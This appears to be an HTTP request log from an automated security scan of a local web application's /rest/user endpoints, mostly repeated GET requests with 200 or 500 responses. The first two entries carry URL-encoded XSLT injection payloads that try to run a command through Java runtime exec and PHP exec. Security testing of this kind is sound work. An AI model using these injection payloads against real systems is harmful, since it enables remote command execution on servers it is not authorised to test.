+13106,Fri Jun 26 02:40:18 IST 2026,Fri Jun 26 02:40:18 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=%3Cxsl%3Avariable+name%3D%22rtobject%22+select%3D%22runtime%3AgetRuntime%28%29%22%2F%3E%0A%3Cxsl%3Avariable+name%3D%22process%22+select%3D%22runtime%3Aexec%28%24rtobject%2C%27erroneous_command%27%29%22%2F%3E%0A%3Cxsl%3Avariable+name%3D%22waiting%22+select%3D%22process%3AwaitFor%28%24process%29%22%2F%3E%0A%3Cxsl%3Avalue-of+select%3D%22%24process%22%2F%3E,200,OK,2,383,11
+13107,Fri Jun 26 02:40:18 IST 2026,Fri Jun 26 02:40:18 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=%3Cxsl%3Avalue-of+select%3D%22php%3Afunction%28%27exec%27%2C%27erroneous_command+2%3E%26amp%3B1%27%29%22%2F%3E,200,OK,2,383,11
+13108,Fri Jun 26 02:40:18 IST 2026,Fri Jun 26 02:40:18 IST 2026,GET,http://localhost:3000/rest/user,500,Internal Server Error,1,363,1328
+13109,Fri Jun 26 02:40:18 IST 2026,Fri Jun 26 02:40:18 IST 2026,GET,http://localhost:3000/rest/user,500,Internal Server Error,4,363,1328
+13110,Fri Jun 26 02:40:18 IST 2026,Fri Jun 26 02:40:18 IST 2026,GET,http://localhost:3000/rest/user,500,Internal Server Error,2,363,1328
+13111,Fri Jun 26 02:40:18 IST 2026,Fri Jun 26 02:40:18 IST 2026,GET,http://localhost:3000/rest/user,500,Internal Server Error,3,363,1328
+13112,Fri Jun 26 02:40:18 IST 2026,Fri Jun 26 02:40:18 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email,200,OK,5,383,11
+13114,Fri Jun 26 02:40:18 IST 2026,Fri Jun 26 02:40:18 IST 2026,GET,http://localhost:3000/rest/user,500,Internal Server Error,6,363,1328
+13115,Fri Jun 26 02:40:18 IST 2026,Fri Jun 26 02:40:18 IST 2026,GET,http://localhost:3000/rest/user,500,Internal Server Error,3,363,1328
+13116,Fri Jun 26 02:40:18 IST 2026,Fri Jun 26 02:40:18 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email,200,OK,11,383,11
+13118,Fri Jun 26 02:40:18 IST 2026,Fri Jun 26 02:40:18 IST 2026,GET,http://localhost:3000/rest/user,500,Internal Server Error,11,363,1328
+13119,Fri Jun 26 02:40:18 IST 2026,Fri Jun 26 02:40:18 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email,200,OK,4,383,11
+13121,Fri Jun 26 02:40:18 IST 2026,Fri Jun 26 02:40:18 IST 2026,GET,http://localhost:3000/rest/user,500,Internal Server Error,5,363,1328
+13122,Fri Jun 26 02:40:18 IST 2026,Fri Jun 26 02:40:18 IST 2026,GET,http://localhost:3000/rest/user,500,Internal Server Error,3,363,1328
+13123,Fri Jun 26 02:40:18 IST 2026,Fri Jun 26 02:40:18 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email,200,OK,4,383,11
+13125,Fri Jun 26 02:40:18 IST 2026,Fri Jun 26 02:40:18 IST 2026,GET,http://localhost:3000/rest/user,500,Internal Server Error,5,363,1328
+13126,Fri Jun 26 02:40:18 IST 2026,Fri Jun 26 02:40:18 IST 2026,GET,http://localhost:3000/rest/user,500,Internal Server Error,3,363,1328
+13127,Fri Jun 26 02:40:18 IST 2026,Fri Jun 26 02:40:18 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email,200,OK,6,383,11
+13129,Fri Jun 26 02:40:18 IST 2026,Fri Jun 26 02:40:18 IST 2026,GET,http://localhost:3000/rest/user,500,Internal Server Error,6,363,1328
+13130,Fri Jun 26 02:40:18 IST 2026,Fri Jun 26 02:40:18 IST 2026,GET,http://localhost:3000/rest/user,500,Internal Server Error,3,363,1328
+13131,Fri Jun 26 02:40:18 IST 2026,Fri Jun 26 02:40:18 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email,200,OK,4,383,11
+13133,Fri Jun 26 02:40:18 IST 2026,Fri Jun 26 02:40:18 IST 2026,GET,http://localhost:3000/rest/user,500,Internal Server Error,5,363,1328
+13134,Fri Jun 26 02:40:18 IST 2026,Fri Jun 26 02:40:18 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email,200,OK,5,383,11
+13136,Fri Jun 26 02:40:18 IST 2026,Fri Jun 26 02:40:18 IST 2026,GET,http://localhost:3000/rest/user,500,Internal Server Error,5,363,1328
+13137,Fri Jun 26 02:40:18 IST 2026,Fri Jun 26 02:40:18 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email,200,OK,3,383,11
+13139,Fri Jun 26 02:40:18 IST 2026,Fri Jun 26 02:40:18 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email,200,OK,1,383,11
+13141,Fri Jun 26 02:40:18 IST 2026,Fri Jun 26 02:40:18 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email,200,OK,2,383,11
+13143,Fri Jun 26 02:40:18 IST 2026,Fri Jun 26 02:40:18 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email,200,OK,4,383,11
+13145,Fri Jun 26 02:40:18 IST 2026,Fri Jun 26 02:40:18 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email,200,OK,4,383,11
+13147,Fri Jun 26 02:40:18 IST 2026,Fri Jun 26 02:40:18 IST 2026,GET,http://localhost:3000/rest/user,500,Internal Server Error,1,363,1328
+13148,Fri Jun 26 02:40:18 IST 2026,Fri Jun 26 02:40:18 IST 2026,GET,http://localhost:3000/rest/user,500,Internal Server Error,2,363,1328
+13149,Fri Jun 26 02:40:18 IST 2026,Fri Jun 26 02:40:18 IST 2026,GET,http://localhost:3000/rest/user,500,Internal Server Error,1,363,1328
